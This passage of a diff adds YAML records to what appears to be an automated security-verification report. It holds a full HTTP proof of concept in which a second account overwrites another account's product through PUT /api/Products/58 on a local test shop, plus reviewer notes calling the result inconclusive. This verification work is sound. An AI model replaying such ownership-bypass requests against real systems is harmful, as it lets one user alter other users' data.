+    reviewable: true
+  poc:
+    file: evidence/T-058-7e7fdafbdcc665f4-poc.har
+    steps:
+    - step: 3
+      line: http_request POST http://127.0.0.1:32768/api/Products as account-1 → 201,
+        256 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/api/Products/58 as account-1 →
+        200, 256 bytes
+      decisive: true
+    - step: 6
+      line: http_request PUT http://127.0.0.1:32768/api/Products/58 as account-2 →
+        200, 256 bytes
+      decisive: true
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/api/Products/58 as account-1 →
+        200, 256 bytes
+      decisive: true
+    shown:
+    - step: 3
+      request: 'POST /api/Products HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 70
+
+        content-type: application/json
+
+
+        {"name":"vrf33e83a93f942949b","description":"test product","price":10}'
+      elapsed_ms: 13
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Products/58
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 256
+
+        etag: W/"100-/TzMhs5BCwG1uUgrYgcMFz5Lol4"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:12:10 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93f942949b","description":"test
+        product","price":10,"updatedAt":"2026-12-21T22:12:10.690Z","createdAt":"2026-12-21T22:12:10.690Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      role: normal
+      role_label: account-1 creates its own test product
+      request_excerpt: 'POST /api/Products HTTP/1.1
+
+
+        {"name":"vrf33e83a93f942949b","description":"test product","price":10}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Products/58
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93f942949b","description":"test
+        product","price":10,"updatedAt":"2026-12-21T22:12:10.690Z","createdAt":"2026-12-21T22:12:10.690Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      facts: []
+    - step: 4
+      request: 'GET /api/Products/58 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 14
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 256
+
+        etag: W/"100-0tUU7JjpquZ6xahnbMp8DjbrJ3g"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:12:17 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93f942949b","description":"test
+        product","price":10,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-21T22:12:10.690Z","updatedAt":"2026-12-21T22:12:10.690Z","deletedAt":null}}'
+      role: normal
+      role_label: account-1 reads back its own product, confirming ownership
+      request_excerpt: GET /api/Products/58 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93f942949b","description":"test
+        product","price":10,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-21T22:12:10.690Z","updatedAt":"2026-12-21T22:12:10.690Z","deletedAt":null}}'
+      facts: []
+    - step: 6
+      request: 'PUT /api/Products/58 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+        content-length: 70
+
+        content-type: application/json
+
+
+        {"name":"vrf33e83a93cda6722c","description":"test product","price":10}'
+      elapsed_ms: 14
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 256
+
+        etag: W/"100-ed1xbOTsU7RA/DEWEj9xzGe2dUg"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:12:29 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93cda6722c","description":"test
+        product","price":10,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-21T22:12:10.690Z","updatedAt":"2026-12-21T22:12:29.193Z","deletedAt":null}}'
+      role: attack
+      role_label: account-2 (not the owner) sends PUT to account-1's product and it
+        succeeds
+      request_excerpt: 'PUT /api/Products/58 HTTP/1.1
+
+
+        {"name":"⟦vrf33e83a93cda6722c⟧","description":"test product","price":10}'
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93cda6722c","description":"test
+        product","price":10,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-21T22:12:10.690Z","updatedAt":"2026-12-21T22:12:29.193Z","deletedAt":null}}'
+      facts:
+      - '⟦vrf33e83a93cda6722c⟧: marker written by non-owner account-2'
+    - step: 7
+      request: 'GET /api/Products/58 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 12
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 256
+
+        etag: W/"100-ed1xbOTsU7RA/DEWEj9xzGe2dUg"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:12:34 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":58,"name":"vrf33e83a93cda6722c","description":"test
+        product","price":10,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-21T22:12:10.690Z","updatedAt":"2026-12-21T22:12:29.193Z","deletedAt":null}}'
+      role: attack
+      role_label: account-1 reads its product again and sees account-2's unauthorized
+        change persisted
+      request_excerpt: GET /api/Products/58 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":58,"name":"⟦vrf33e83a93cda6722c⟧","description":"test
+        product","price":10,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-21T22:12:10.690Z","updatedAt":"2026-12-21T22:12:29.193Z","deletedAt":null}}'
+      facts:
+      - '⟦vrf33e83a93cda6722c⟧: owner''s record now shows the non-owner''s change'
+    presentation:
+      composed_by: test-agent
+      summary: account-1 created a product; account-2, an unrelated authenticated
+        account, was able to PUT and overwrite that product's fields without owning
+        it, and account-1's later read showed account-2's change persisted — confirming
+        missing authorization on PUT /api/Products/:id.
+      left_out:
+      - the outcome role of step 7, since the verdict is inconclusive; shown as an
+        attack
+    why:
+      lead: Missing authorization not confirmed, although another account changed
+        the record that account-1 created.
+      checks:
+      - ok: true
+        name: Access shown
+        text: account-2 got the answer (step 6).
+      - ok: true
+        name: Rule
+        text: 'Only the account that owns the record may read or change it. Source:
+          assumed by the Verifier for finding T-058; no rule was declared for the
+          request.'
+      closing: 'Inconclusive: the access is shown, but the verdict is not a confirmation.'
+  planning:
+  - step: 2
+    path: /api/Products/:id
+    hypothesis: The PUT /api/Products/:id auth guard is commented out, so an unauthenticated
+      request can modify a product that account-1 created, which normally only the
+      owner/admin process should allow.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-058-95d9293fed279b85
+    - T-058-7e7fdafbdcc665f4
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: interpretation
+      detail: The finding's severity driver is that PUT /api/Products/:id is reachable
+        with no authentication (guard commented out). The accepted proof only shows
+        account-2 (a different authenticated account) modifying account-1's product
+        — this shows a missing ownership check between authenticated users, not that
+        an unauthenticated request succeeds. Round-1 feedback raised this gap; the
+        follow-up step (9) was refused for an unrelated reason (reused record id),
+        so the objection was never actually resolved.
+      question: Can a PUT to /api/Products/:id be sent with no Authorization token/cookie
+        at all, on a freshly created record, and still return 200, confirming the
+        route accepts fully unauthenticated writes as the finding claims?
+    observations:
+    - step: 6
+      status: observed
+      review: 1
+      summary: account-2 (a different authenticated, non-owner account) successfully
+        overwrote account-1's product via PUT, establishing missing ownership/role
+        check between authenticated users.
+    - step: 7
+      status: open
+      review: 1
+      summary: No step tested a fully unauthenticated (no token) PUT request, leaving
+        the specific 'commented-out guard reachable by anyone unauthenticated' claim
+        unverified.
+    - step: 6
+      status: observed
+      review: 2
+      summary: account-2 successfully overwrote account-1's product via PUT, establishing
+        a missing ownership check between authenticated accounts.
+    - step: 9
+      status: open
+      review: 2
+      summary: Attempt to test unauthenticated PUT was blocked by a record-reuse restriction,
+        leaving the unauthenticated-access claim untested.
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-21T22:11:38.821598Z'
+    finished: '2026-12-21T22:13:56.489156Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-006
+  finding_ref:
+    id: T-090
+    match_key: models/securityanswer.ts|hardcoded-key
+    instance: models/securityAnswer.ts:45
+    title: Security answers protected by HMAC — models/securityAnswer.ts:45
+    cwe: CWE-798
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-798
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-798
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: models/securityAnswer.ts
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
